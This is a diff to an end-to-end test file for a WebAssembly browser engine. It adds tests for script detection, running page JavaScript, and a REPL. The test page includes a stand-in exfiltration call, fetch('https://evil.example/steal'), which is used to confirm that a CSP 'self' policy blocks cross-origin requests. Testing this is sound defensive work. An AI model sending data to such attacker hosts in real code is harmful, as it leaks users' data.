@@ -9,6 +9,7 @@ import path from "node:path";
 import { execFileSync } from "node:child_process";
 import {
   hasLiveFrame,
+  homeHtml,
   isUnknownControlReply,
   raceProxyAttempts,
   readBoundedBytes,
@@ -448,12 +449,86 @@ async function splitMediaDecodeAndPaintE2e() {
       assert.ok(subRes.url.includes("choice=c"), `${label}: expected choice=c in GET URL, got ${subRes.url}`);
       assert.ok(!subRes.url.includes("choice=b"), `${label}: stale choice=b leaked into GET URL ${subRes.url}`);
     }
+
+    // 6. V13 browser_web_has_scripts gate on ALIEN_WEB_WASM (zero lazy JS load on static about:home)
+    if (process.env.ALIEN_WEB_WASM) {
+      assert.equal(typeof W.e.browser_web_has_scripts, "function",
+        "ALIEN_WEB_WASM must export browser_web_has_scripts");
+    }
+    if (typeof W.e.browser_web_has_scripts === "function") {
+      const staticHtml = homeHtml();
+      const scriptedHtml = "<!doctype html><html><body><p id=\"n\">0</p><script>let x=1;</script></body></html>";
+      const hasStatic = W.withStrings([staticHtml], ([p, l]) => Number(W.e.browser_web_has_scripts(p.v, l)));
+      const hasScript = W.withStrings([scriptedHtml], ([p, l]) => Number(W.e.browser_web_has_scripts(p.v, l)));
+      assert.equal(hasStatic, 0, "homeHtml() static page must return 0 (zero lazy JS load)");
+      assert.equal(hasScript, 1, "scripted page must return 1");
+    }
   } finally {
     cleanup();
   }
 }
 
-for (const t of [claimedStreamWins, heldResultAfterClaimedFailure, reclaimAfterFailure, firstFinisherWithoutPartials, allFailAndAbort, boundedSubresourceStream, overlayAndAmlFollowGuards, streamingFieldResetAndUnknownControl, bootValidationFallback, splitMediaDecodeAndPaintE2e]) {
+async function lazyJsWasmWorkerE2e() {
+  const jsPath = process.env.ALIEN_JS_WASM || "";
+  if (!jsPath) {
+    console.log("[SKIP] browser_demo proxy race: lazyJsWasmWorkerE2e (ALIEN_JS_WASM not set)");
+    return;
+  }
+  const jsBytes = fs.readFileSync(jsPath);
+  assert.ok(jsBytes.length > 0 && jsBytes.length <= 1800000, `lazy JS wasm size out of bounds: ${jsBytes.length}`);
+  const jsMod = new WebAssembly.Module(jsBytes);
+  assert.equal(WebAssembly.Module.imports(jsMod).length, 0, "lazy JS wasm must have 0 imports");
+  const jsInst = await WebAssembly.instantiate(jsMod, {});
+  const J = new AlienWasm(jsInst.exports);
+
+  assert.equal(Number(J.e.browser_js_version()), 13, "browser_js_version() must return 13");
+
+  const pageHtml = `<!doctype html><html><body>` +
+    `<div id="card" class="box" data-user-id="42">Init</div>` +
+    `<p class="item">A</p><p class="item">B</p>` +
+    `<script>` +
+    `let el = document.getElementById("card");` +
+    `el.classList.add("active");` +
+    `let hasAct = el.classList.contains("active");` +
+    `let uid = el.dataset.userId;` +
+    `let items = document.querySelectorAll(".item");` +
+    `let parsed = JSON.parse('{"k":7}');` +
+    `let str = JSON.stringify({k: parsed.k, ok: true});` +
+    `console.log("init:" + hasAct + ":" + uid + ":" + items.length + ":" + str);` +
+    `queueMicrotask(() => { console.log("micro:1"); });` +
+    `setTimeout(() => { console.log("timer:1"); }, 5);` +
+    `fetch("https://app.example/api/data");` +
+    `fetch("https://evil.example/steal");` +
+    `</script></body></html>`;
+
+  const execRes = J.withStrings(
+    [pageHtml, "https://app.example/", "", "", "", "", "'self'"],
+    (h, u, st, ck, ev, fc, cs) => J.callJson("browser_js_exec_page_json", [...h, ...u, ...st, ...ck, ...ev, ...fc, ...cs]),
+  );
+  assert.ok(execRes && execRes.ok === true, "browser_js_exec_page_json must succeed");
+  assert.ok(execRes.scripts_ran >= 1, "expected at least 1 script executed");
+  assert.ok(Array.isArray(execRes.logs), "expected logs array");
+  const joinedLogs = execRes.logs.join("|");
+  assert.ok(joinedLogs.includes("init:true:42:2:"), `expected classList/dataset/qsa/JSON log, got: ${joinedLogs}`);
+  assert.ok(joinedLogs.includes("micro:1"), `expected microtask log, got: ${joinedLogs}`);
+  assert.ok(joinedLogs.includes("timer:1"), `expected timer log, got: ${joinedLogs}`);
+  assert.ok(Array.isArray(execRes.pending_fetches), "expected pending_fetches array");
+  assert.ok(execRes.pending_fetches.includes("https://app.example/api/data"),
+    `expected same-origin fetch queued, got: ${JSON.stringify(execRes.pending_fetches)}`);
+  assert.ok(!execRes.pending_fetches.some((u) => u.includes("evil.example")),
+    `CSP 'self' must block cross-origin fetch, got: ${JSON.stringify(execRes.pending_fetches)}`);
+
+  // DevTools REPL evaluation against saved state
+  const stateJson = JSON.stringify(execRes.state || {});
+  const replRes = J.withStrings(
+    [pageHtml, "https://app.example/", stateJson, "1 + 2 * 3"],
+    (h, u, st, ex) => J.callJson("browser_js_eval_repl_json", [...h, ...u, ...st, ...ex]),
+  );
+  assert.ok(replRes && replRes.ok === true, "browser_js_eval_repl_json must succeed");
+  assert.equal(replRes.value, "7", `expected REPL value "7", got: ${JSON.stringify(replRes)}`);
+}
+
+for (const t of [claimedStreamWins, heldResultAfterClaimedFailure, reclaimAfterFailure, firstFinisherWithoutPartials, allFailAndAbort, boundedSubresourceStream, overlayAndAmlFollowGuards, streamingFieldResetAndUnknownControl, bootValidationFallback, splitMediaDecodeAndPaintE2e, lazyJsWasmWorkerE2e]) {
   await t();
   console.log(`[PASS] browser_demo proxy race: ${t.name}`);
 }
